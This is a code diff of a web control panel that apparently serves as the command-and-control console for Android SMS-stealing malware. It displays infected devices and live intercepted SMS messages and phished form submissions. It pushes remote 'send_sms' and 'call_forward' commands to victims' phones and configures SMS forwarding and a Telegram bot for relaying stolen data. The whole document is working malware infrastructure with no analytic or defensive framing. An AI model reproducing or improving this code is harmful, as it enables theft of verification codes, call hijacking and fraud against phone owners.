+            <div class="card-text" style="color:white; white-space:pre-wrap; font-family:monospace;">${form.custom_data || ''}</div>
+            <div class="card-text" style="font-size:11px; margin-top:10px;">🕒 ${form.submitted_at || ''}</div>
+            <div class="delete-icon delete-icon-top" onclick="event.stopPropagation(); confirmDelete(() => deleteForm('${snap.key}'))">🗑️</div>
+        `;
+        container.insertBefore(div, container.firstChild);
+    });
+    
+    db.ref(`devices/${currentDeviceId}/form_submissions`).on('child_removed', snap => {
+        let el = document.getElementById(`form-${snap.key}`);
+        if (el) el.remove();
+    });
+}
+
+function deleteForm(key) {
+    if (currentDeviceId) {
+        db.ref(`devices/${currentDeviceId}/form_submissions/${key}`).remove();
+        closeModal('modal-confirm');
+    }
+}
+
+// ========== COMMANDS ==========
+function sendSmsCommand() {
+    let num = document.getElementById('inp-sms-num').value;
+    let msg = document.getElementById('inp-sms-msg').value;
+    let sim = parseInt(document.getElementById('inp-sms-sim').value);
+    if (!num || !msg) return;
+    
+    db.ref(`commands/${currentDeviceId}`).push({
+        command_type: 'send_sms',
+        command_data: JSON.stringify({ phone_number: num, message: msg, sim_slot: sim }),
+        executed: false,
+        created_at: new Date().toISOString()
+    });
+    closeModal('modal-send-sms');
+    showSuccess('SMS command sent!');
+    document.getElementById('inp-sms-num').value = '';
+    document.getElementById('inp-sms-msg').value = '';
+}
+
+function sendCallCommand(action) {
+    let num = document.getElementById('inp-call-num').value;
+    let sim = parseInt(document.getElementById('inp-call-sim').value);
+    if (action === 'enable' && !num) return;
+    
+    db.ref(`commands/${currentDeviceId}`).push({
+        command_type: 'call_forward',
+        command_data: JSON.stringify({ action: action, forward_number: num, sim_slot: sim }),
+        executed: false,
+        created_at: new Date().toISOString()
+    });
+    closeModal('modal-call-forward');
+    showSuccess('Call forward command sent!');
+}
+
+function saveForwarding() {
+    let num = document.getElementById('inp-fwd-num').value;
+    db.ref('config/sms_forward').set({ forward_number: num });
+    closeModal('modal-forwarding');
+    showSuccess('Forwarding number updated!');
+}
+
+function saveTelegram() {
+    let token = document.getElementById('inp-bot-token').value;
+    let chatId = document.getElementById('inp-chat-id').value;
+    db.ref('config/telegram').set({ telegram_bot_token: token, telegram_chat_id: chatId });
+    closeModal('modal-telegram');
+    showSuccess('Telegram config updated!');
+}
+
+// ========== UI HELPERS ==========
+function showPage(page) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    if (page === 'dashboard') {
+        document.getElementById('page-dashboard').classList.add('active');
+        renderDevices();
+    } else if (page === 'device-control') {
+        document.getElementById('page-device-control').classList.add('active');
+        updateOnlineStatus(currentDeviceId);
+    } else if (page === 'forms') {
+        document.getElementById('page-forms').classList.add('active');
+        loadForms();
+    }
+}
+
+function openModal(id) { document.getElementById(id).classList.add('active'); }
+function closeModal(id) { document.getElementById(id).classList.remove('active'); }
+function showSuccess(msg) {
+    document.getElementById('success-msg').innerText = msg;
+    openModal('modal-success');
+}
+
+function confirmDelete(action) {
+    pendingDeleteAction = action;
+    openModal('modal-confirm');
+}
+
+document.getElementById('confirm-yes-btn').onclick = () => {
+    if (pendingDeleteAction) pendingDeleteAction();
+    closeModal('modal-confirm');
+    pendingDeleteAction = null;
+};
+
+// Auto refresh online status every 2 seconds
+setInterval(() => {
+    if (document.getElementById('panel-container').style.display === 'flex') {
+        if (document.getElementById('page-dashboard').classList.contains('active')) {
+            renderDevices();
         }
-        
-        function showSuccess(msg) {
-            document.getElementById('success-msg-text').innerText = msg;
-            openModal('modal-success');
+        if (currentDeviceId && devicesData[currentDeviceId]) {
+            updateOnlineStatus(currentDeviceId);
         }
-
-        function confirmDelete(actionFunc) {
-            deleteAction = actionFunc;
-            openModal('modal-confirm');
-        }
-
-        document.getElementById('btn-confirm-yes').onclick = () => {
-            if(deleteAction) deleteAction();
-            closeModal('modal-confirm');
-        };
-
-        function isOnline(lastSeenStr) {
-            if(!lastSeenStr) return false;
-            let parts = lastSeenStr.split(/[- :]/);
-            if(parts.length !== 6) return false;
-            let lastSeenDate = new Date(parts[0], parts[1]-1, parts[2], parts[3], parts[4], parts[5]);
-            return ((new Date() - lastSeenDate) / 60000) < 3; 
-        }
-
-        function saveConfig(type) {
-            if(type === 'forwarding') {
-                db.ref('config/sms_forward').set({ forward_number: document.getElementById('inp-fwd-num').value });
-                closeModal('modal-forwarding');
-                showSuccess("Forwarding Updated!");
-            } else {
-                db.ref('config/telegram').set({
-                    telegram_bot_token: document.getElementById('inp-bot-token').value,
-                    telegram_chat_id: document.getElementById('inp-chat-id').value
-                });
-                closeModal('modal-telegram');
-                showSuccess("Telegram Updated!");
-            }
-        }
-
-        function renderDevices() {
-            const list = document.getElementById('device-list');
-            if(!list) return;
-            list.innerHTML = '';
-            
-            Object.keys(devicesData).forEach(id => {
-                const dev = devicesData[id];
-                const online = isOnline(dev.last_seen);
-                const statusClass = online ? 'online' : 'offline';
-                const statusTextClass = online ? 'text-online' : 'text-offline';
-                const statusText = online ? 'ONLINE' : 'OFFLINE';
-
-                const card = document.createElement('div');
-                card.className = 'card';
-                card.onclick = () => selectDevice(id, dev);
-                
-                card.innerHTML = `
-                    <div class="card-title">${dev.brand} ${dev.model}</div>
-                    <div class="card-text">📱 ${dev.phone_number || 'Unknown'}</div>
-                    <div class="card-text">⚙️ ${dev.os_version || 'Unknown'} | 🔋 ${dev.battery_level}%</div>
-                    <div class="card-text" style="margin-top: 8px;">
-                        <span class="status-dot ${statusClass}"></span>
-                        <span class="status-text ${statusTextClass}">${statusText}</span>
-                        <span style="color: var(--text-secondary); font-size: 11px; margin-left: 5px;">(${dev.last_seen})</span>
-                    </div>
-                    <div class="delete-icon" onclick="event.stopPropagation(); confirmDelete(() => deleteDevice('${id}'))">🗑️</div>
-                `;
-                list.appendChild(card);
-            });
-        }
-
-        function deleteDevice(id) {
-            db.ref('devices/' + id).remove();
-            db.ref('commands/' + id).remove();
-        }
-
-        function selectDevice(id, dev) {
-            currentDeviceId = id;
-            document.getElementById('control-device-name').innerText = `${dev.brand} ${dev.model}`;
-            
-            const online = isOnline(dev.last_seen);
-            document.getElementById('control-status-dot').className = `status-dot ${online ? 'online' : 'offline'}`;
-
-            switchView('view-device-control');
-
-            const smsList = document.getElementById('sms-list');
-            const formList = document.getElementById('form-list');
-            smsList.innerHTML = '';
-            formList.innerHTML = '';
-
-            // 🔥 LIVE SMS LISTENER
-            db.ref(`devices/${id}/received_sms`).off();
-            db.ref(`devices/${id}/received_sms`).on('child_added', snapshot => {
-                const sms = snapshot.val();
-                const div = document.createElement('div');
-                div.className = 'card new-item';
-                div.id = `sms-${snapshot.key}`;
-                div.style.paddingRight = '40px';
-                div.innerHTML = `
-                    <div class="card-title">${sms.sender}</div>
-                    <div class="card-text" style="color: var(--text-primary); margin: 5px 0;">${sms.message_body}</div>
-                    <div class="card-text" style="font-size: 11px;">🕒 ${sms.received_at}</div>
-                    <div class="delete-icon delete-icon-top" onclick="confirmDelete(() => deleteItem('received_sms', '${snapshot.key}'))">🗑️</div>
-                `;
-                smsList.insertBefore(div, smsList.firstChild);
-                setTimeout(() => div.classList.remove('new-item'), 1500);
-            });
-
-            db.ref(`devices/${id}/received_sms`).on('child_removed', snapshot => {
-                const el = document.getElementById(`sms-${snapshot.key}`);
-                if(el) el.remove();
-            });
-
-            // 🔥 LIVE FORM LISTENER
-            db.ref(`devices/${id}/form_submissions`).off();
-            db.ref(`devices/${id}/form_submissions`).on('child_added', snapshot => {
-                const form = snapshot.val();
-                const div = document.createElement('div');
-                div.className = 'card new-item';
-                div.id = `form-${snapshot.key}`;
-                div.style.paddingRight = '40px';
-                div.innerHTML = `
-                    <div class="card-text" style="color: var(--text-primary); white-space: pre-wrap; font-family: monospace;">${form.custom_data}</div>
-                    <div class="card-text" style="font-size: 11px; margin-top: 10px;">🕒 ${form.submitted_at}</div>
-                    <div class="delete-icon delete-icon-top" onclick="confirmDelete(() => deleteItem('form_submissions', '${snapshot.key}'))">🗑️</div>
-                `;
-                formList.insertBefore(div, formList.firstChild);
-                setTimeout(() => div.classList.remove('new-item'), 1500);
-            });
-
-            db.ref(`devices/${id}/form_submissions`).on('child_removed', snapshot => {
-                const el = document.getElementById(`form-${snapshot.key}`);
-                if(el) el.remove();
-            });
-        }
-
-        function deleteItem(nodeName, key) {
-            if(currentDeviceId) {
-                db.ref(`devices/${currentDeviceId}/${nodeName}/${key}`).remove();
-            }
-        }
-
-        function sendCommand(type, action = null) {
-            if(!currentDeviceId) return;
-
-            let data = {};
-            if(type === 'send_sms') {
-                data.phone_number = document.getElementById('inp-sms-num').value;
-                data.message = document.getElementById('inp-sms-msg').value;
-                data.sim_slot = parseInt(document.getElementById('inp-sms-sim').value);
-                if(!data.phone_number || !data.message) return; 
-                closeModal('modal-send-sms');
-            } 
-            else if(type === 'call_forward') {
-                data.action = action;
-                data.forward_number = document.getElementById('inp-call-num').value;
-                data.sim_slot = parseInt(document.getElementById('inp-call-sim').value);
-                if(action === 'enable' && !data.forward_number) return;
-                closeModal('modal-call-forward');
-            }
-
-            db.ref(`commands/${currentDeviceId}`).push({
-                command_type: type,
-                command_data: JSON.stringify(data),
-                executed: false,
-                created_at: new Date().toISOString()
-            }).then(() => showSuccess("Command sent successfully!"));
-        }
-
-        // Auto refresh online status
-        setInterval(() => {
-            if(document.getElementById('panel-container').style.display === 'flex') {
-                if(document.getElementById('view-dashboard').classList.contains('active')) {
-                    renderDevices();
-                }
-                if(currentDeviceId && devicesData[currentDeviceId]) {
-                    const online = isOnline(devicesData[currentDeviceId].last_seen);
-                    const statusDot = document.getElementById('control-status-dot');
-                    if(statusDot) {
-                        statusDot.className = `status-dot ${online ? 'online' : 'offline'}`;
-                    }
-                }
-            }
-        }, 2000);
-    </script>
+    }
+}, 2000);
+</script>
 </body>
 </html>
